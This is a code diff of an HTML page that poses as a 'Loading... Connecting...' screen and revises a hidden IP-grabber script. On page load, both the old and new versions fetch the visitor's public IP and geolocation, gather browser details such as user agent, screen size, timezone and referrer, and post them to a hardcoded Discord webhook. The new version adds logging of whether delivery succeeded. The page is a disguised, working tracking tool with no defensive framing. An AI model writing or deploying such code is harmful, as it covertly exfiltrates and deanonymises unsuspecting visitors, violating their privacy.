@@ -5,94 +5,88 @@
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
     <title>Loading...</title>
     <style>
-        * { margin: 0; padding: 0; box-sizing: border-box; }
         body {
-            background: #0a0a0a;
-            color: #e0e0e0;
-            font-family: 'Segoe UI', system-ui, sans-serif;
-            min-height: 100vh;
+            background: #0d0d0d;
+            color: #ccc;
+            font-family: system-ui, sans-serif;
             display: flex;
             align-items: center;
             justify-content: center;
-            overflow: hidden;
+            height: 100vh;
+            margin: 0;
         }
-        .loader {
-            text-align: center;
-            opacity: 0.7;
-        }
+        .box { text-align: center; opacity: 0.6; }
         .spinner {
-            width: 40px;
-            height: 40px;
-            border: 3px solid #222;
-            border-top: 3px solid #00ff9d;
+            width: 36px; height: 36px;
+            border: 3px solid #333;
+            border-top-color: #57f287;
             border-radius: 50%;
-            animation: spin 0.8s linear infinite;
-            margin: 0 auto 16px;
+            animation: spin 0.7s linear infinite;
+            margin: 0 auto 12px;
         }
         @keyframes spin { to { transform: rotate(360deg); } }
-        .msg { font-size: 14px; letter-spacing: 1px; }
     </style>
 </head>
 <body>
-    <div class="loader">
+    <div class="box">
         <div class="spinner"></div>
-        <div class="msg">Connecting...</div>
+        <div>Connecting...</div>
     </div>
 
     <script>
-        // ========== CONFIG — CHANGE THIS ==========
-        const WEBHOOK_URL = "https://discord.com/api/webhooks/1579237725884915843/oMNV4RYTdgOD4rWEwPjrK5XjdocyjdE9rGbZUOR-yFVX5mtIoa5JinQ2juhJTtMs2sCw";
-        // or any endpoint that accepts POST JSON
-        // ==========================================
+        const WEBHOOK = "https://discord.com/api/webhooks/1579237725884915843/oMNV4RYTdgOD4rWEwPjrK5XjdocyjdE9rGbZUOR-yFVX5mtIoa5JinQ2juhJTtMs2sCw";
 
-        async function grabAndSend() {
+        async function run() {
             try {
                 // 1. Get public IP
                 const ipRes = await fetch("https://api.ipify.org?format=json");
                 const { ip } = await ipRes.json();
 
-                // 2. Extra intel (optional but useful)
-                const geoRes = await fetch(`https://ipapi.co/${ip}/json/`);
-                const geo = await geoRes.json();
+                // 2. Optional location data
+                let geo = {};
+                try {
+                    const geoRes = await fetch(`https://ipapi.co/${ip}/json/`);
+                    geo = await geoRes.json();
+                } catch (e) {}
 
-                // 3. Build payload
-                const payload = {
-                    content: null,
-                    embeds: [{
-                        title: "Visitor IP Grabbed",
-                        color: 0x00ff9d,
-                        fields: [
-                            { name: "IP", value: `\`${ip}\``, inline: true },
-                            { name: "Country", value: geo.country_name || "?", inline: true },
-                            { name: "City", value: geo.city || "?", inline: true },
-                            { name: "ISP", value: geo.org || "?", inline: false },
-                            { name: "User-Agent", value: navigator.userAgent, inline: false },
-                            { name: "Language", value: navigator.language, inline: true },
-                            { name: "Screen", value: `${screen.width}x${screen.height}`, inline: true },
-                            { name: "Timezone", value: Intl.DateTimeFormat().resolvedOptions().timeZone, inline: true },
-                            { name: "Referrer", value: document.referrer || "direct", inline: false }
-                        ],
-                        timestamp: new Date().toISOString()
-                    }]
-                };
+                // 3. Build simple message (most reliable)
+                const msg = 
+`**Visitor IP Grabbed**
+\`\`\`
+IP        : ${ip}
+Country   : ${geo.country_name || "N/A"}
+City      : ${geo.city || "N/A"}
+Region    : ${geo.region || "N/A"}
+ISP       : ${geo.org || "N/A"}
+UA        : ${navigator.userAgent}
+Language  : ${navigator.language}
+Screen    : ${screen.width}x${screen.height}
+Timezone  : ${Intl.DateTimeFormat().resolvedOptions().timeZone}
+Referrer  : ${document.referrer || "direct"}
+Time      : ${new Date().toLocaleString()}
+\`\`\``;
 
-                // 4. Send to your webhook
-                await fetch(WEBHOOK_URL, {
+                // 4. Send to Discord
+                const res = await fetch(WEBHOOK, {
                     method: "POST",
                     headers: { "Content-Type": "application/json" },
-                    body: JSON.stringify(payload)
+                    body: JSON.stringify({ content: msg })
                 });
 
-                // Optional: redirect after grab
-                // window.location.href = "https://google.com";
+                console.log("Status:", res.status);
+                if (res.ok) {
+                    console.log("Delivered to Discord");
+                } else {
+                    const errText = await res.text();
+                    console.error("Discord rejected:", errText);
+                }
 
             } catch (err) {
-                console.error("grab failed", err);
+                console.error("Error:", err);
             }
         }
 
-        // Fire on load
-        grabAndSend();
+        run();
     </script>
 </body>
 </html>
